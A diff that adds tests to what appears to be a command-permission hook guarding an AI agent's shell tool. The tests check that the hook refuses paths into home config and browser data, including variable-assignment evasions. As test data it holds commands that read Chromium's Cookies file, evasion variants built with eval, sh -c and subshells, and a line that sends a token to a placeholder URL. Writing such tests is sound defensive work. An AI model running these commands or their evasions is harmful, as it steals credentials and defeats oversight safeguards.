@@ -141,11 +141,50 @@ class WhatAWildcardReaches(HookCase):
                 self.assert_refused(self.run_command(command), command)
         self.assert_allowed(self.run_command("ssh host '/usr/bin/ls /srv/data/*/*'"), "a remote folder that holds no homes")
 
+    def test_known_scratch_paths_are_allowed_by_the_decision_itself(self):
+        core = load(CORE)
+        for command in (STUDY_JUDGE_SCRIPT, STUDY_FROZEN_LIST,
+                        'N="$HOME/.t3/scratch/my study"; ls "$N"/frozen/home/.config/*',
+                        "rg 'runs/*/*/job|cases/*/*/job' notes.md", "ls docs/*/*/{a,b}/*/*"):
+            with self.subTest(command=command):
+                self.assertIsNone(core.decide("Bash", {"command": command.replace("{home}", str(self.home))},
+                                              lambda _: None, str(self.home)))
+
+    def test_only_definite_path_assignments_are_trusted(self):
+        self.assert_refused(self.run_command("HOME=/tmp/safe; ls $HOME/.config/*"))
+        self.assert_refused(self.run_command("N=~/.config/chromium; cat < $N/Default/Cookies"))
+        for mutation in (
+            'for x in "$@"; do N=/tmp; done', 'select x in a; do N=/tmp; done',
+            'if false; then for x in a; do echo hi; done; N=/tmp; fi',
+            'function f { N=/tmp; }', 'false &&\nN=/tmp', 'true || # skip\nN=/tmp',
+            'echo x |\nN=/tmp', '(N=/tmp)', '{ N=/tmp; }', 'N=(~ /tmp)',
+            'N=/tmp; N=$(pwd)/', 'N=/tmp; printf -v N %s ~', 'N=/tmp; mapfile N',
+            'N=/tmp; eval "N=~"', 'N=/tmp; source example.sh',
+        ):
+            with self.subTest(mutation=mutation):
+                self.assert_refused(self.run_command('N=~; ' + mutation + '; ls "$N"/.config/*'), mutation)
+
+    def test_variable_scope_at_each_nested_command(self):
+        for inner in ('$(ls "$N"/.config/*)', '`ls "$N"/.config/*`', '<(ls "$N"/.config/*)'):
+            with self.subTest(inner=inner):
+                self.assert_refused(self.run_command('N=~; echo ' + inner + '; N=/tmp'))
+                self.assert_allowed(self.run_command('N=/tmp; echo ' + inner + '; N=~'))
+        self.assert_refused(self.run_command("""N=/tmp; sh -c 'N=~; ls "$N"/.config/*'"""))
+        self.assert_refused(self.run_command('ls ~/work/frozen/home/Library/*/Arc'))
+        for mutation in ('(N=/tmp)', 'false && N=/tmp', 'if false; then N=/tmp; fi'):
+            with self.subTest(mutation=mutation):
+                self.assert_refused(self.run_command('N=~/.config/chromium; ' + mutation + '; cat "$N"/Default/Cookies'))
+
+    def test_refusal_does_not_disclose_a_variable_value(self):
+        core = load(CORE)
+        refusal = core.decide("Bash", {"command": 'TOKEN=syntheticMarker; open "https://example.invalid/?token=$TOKEN"'},
+                              lambda _: None, "/home/owner")
+        self.assertTrue(refusal)
+        self.assertNotIn("syntheticMarker", refusal[1])
+
     def test_the_work_computer_answers_the_marked_cases_the_old_way(self):
         core = load(hook_of(WORK).with_name("browse_only.py"))
-        commands, _ = core._scan_shell("N=/tmp; ls $N")
-        self.assertTrue(commands)
-        self.assertTrue(all("uncond" not in command for command in commands))
+        self.assertTrue(core.decide("Bash", {"command": "N=/tmp; ls $N/*/*"}, lambda _: None, "/home/owner"))
         marked = [case for case in cases() if case.get("profile")]
         self.assertTrue(marked)
         for case in marked:
